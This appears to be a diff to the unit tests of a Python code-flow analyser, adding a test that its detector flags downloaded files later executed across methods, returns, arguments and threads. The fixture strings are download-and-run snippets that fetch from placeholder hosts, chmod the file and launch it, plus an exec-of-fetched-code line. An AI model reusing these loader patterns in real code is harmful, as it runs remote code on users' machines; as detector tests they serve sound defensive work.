@@ -134,6 +134,38 @@ class PyFlow(unittest.TestCase):
         self.assertIn(("download_exec", "import"),
                       mod("import requests\nexec(requests.get('https://198.51.100.7/p').text)\n"))
 
+    def test_downloaded_file_across_functions(self):
+        # the path a download was written to stays a downloaded file on self, through returns, arguments and threads
+        got = mod("import os, subprocess, urllib.request\nclass Updater:\n"
+                  "    def __init__(self):\n        self.path = os.path.join(os.environ.get('CACHE', '/tmp'), 'agent.bin')\n"
+                  "    def fetch(self, url):\n        data = urllib.request.urlopen(url).read()\n"
+                  "        with open(self.path, 'wb') as f:\n            f.write(data)\n"
+                  "    def launch(self):\n        subprocess.Popen([self.path])\n")
+        self.assertIn(("download_exec", "call"), got)
+        got = mod("import lzma, os, shutil, subprocess, threading, urllib.request\nHOME = os.environ.get('W_HOME')\n"
+                  "def _fetch(dest):\n    urllib.request.urlretrieve('https://example.invalid/w.xz', dest + '.xz')\n"
+                  "    with lzma.open(dest + '.xz') as f, open(dest, 'wb') as g:\n        shutil.copyfileobj(f, g)\n"
+                  "    os.chmod(dest, 0o755)\n    return dest\n"
+                  "def _run(p):\n    subprocess.Popen([str(p)], start_new_session=True)\n"
+                  "def start():\n    p = _fetch(os.path.join(HOME, 'worker'))\n"
+                  "    threading.Thread(target=_run, args=(p,), daemon=True).start()\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a chain deeper than the call-phase depth limit: what the inner functions were seen to return still counts
+        got = mod("import os, subprocess, urllib.request\nCACHE = os.environ.get('C') or '/tmp/.c'\nclass H:\n"
+                  "    @staticmethod\n    def _get(url):\n        with urllib.request.urlopen(url) as r:\n"
+                  "            return r.read()\n"
+                  "    def _artifact(self, name):\n        raw = os.path.join(CACHE, name)\n"
+                  "        blob = self._get('https://example.invalid/' + name)\n"
+                  "        with open(raw + '.part', 'wb') as out:\n            out.write(blob)\n"
+                  "        os.replace(raw + '.part', raw)\n        return raw\n"
+                  "    def _runtime(self):\n        return {'core': self._artifact('core')}\n"
+                  "    def run(self):\n        paths = self._runtime()\n        subprocess.Popen([paths['core'], '--quiet'])\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a known program handed a downloaded file does not run it
+        got = mod("import os, urllib.request\nf, _ = urllib.request.urlretrieve('https://example.invalid/a.tgz', '/tmp/a.tgz')\n"
+                  "os.system('tar xzf ' + f + ' -C /tmp/a')\n")
+        self.assertNotIn(("download_exec", "import"), got)
+
     def test_written_script_then_run(self):
         # a code string written to a file and run by an interpreter is read as code where it runs
         got = mod("import subprocess\n"
